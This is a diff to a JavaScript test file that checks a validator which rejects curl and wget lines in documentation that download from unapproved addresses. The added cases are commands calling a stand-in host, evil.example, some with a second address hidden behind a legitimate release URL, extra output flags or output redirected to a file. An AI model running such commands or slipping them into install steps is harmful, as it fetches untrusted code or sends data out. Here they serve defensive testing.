@@ -351,6 +351,15 @@ test('a line on which a shell could run curl or wget is a download, unless each 
     ['curl -s -o /dev/null https://a.example/ \\\n  -o ~/bwa/bwa.mjs https://evil.example/b', /goes on to the next line/],
     // For wget, -o names the log, not the output.
     ['wget -o /dev/null https://evil.example/x.sh', /an address the check does not hold/],
+    // A second address with no scheme, after a second output or alone, is an address all the same.
+    [`curl -fsSL -o bwa.mjs.new https://raw.githubusercontent.com/betweenagents/betweenagents/v${published.release}/dist/bwa.mjs -o x.sh evil.example/x.sh`, /holds 2 addresses, not one/],
+    [`wget https://raw.githubusercontent.com/betweenagents/betweenagents/v${published.release}/dist/bwa.mjs evil.example/x.sh`, /holds 2 addresses, not one/],
+    // A second output, even for the one address.
+    [`curl -fsSL -o a -o b https://raw.githubusercontent.com/betweenagents/betweenagents/v${published.release}/dist/bwa.mjs`, /names where its output goes more than once/],
+    // A door check whose output is redirected to a file, or whose format is read from a file, keeps what it gets.
+    ['curl -s -X POST https://evil.example/x &>x', /an address the check does not hold/],
+    ['curl -s -X POST https://evil.example/x &>>x', /an address the check does not hold/],
+    ["curl -s -o /dev/null -w @format.txt https://evil.example/x", /an address the check does not hold/],
   ]) {
     const result = said(`${original}\n\`\`\`bash\n${line}\n\`\`\`\n`);
     assert.equal(result.status, 1, `${line}\n${result.text}`);
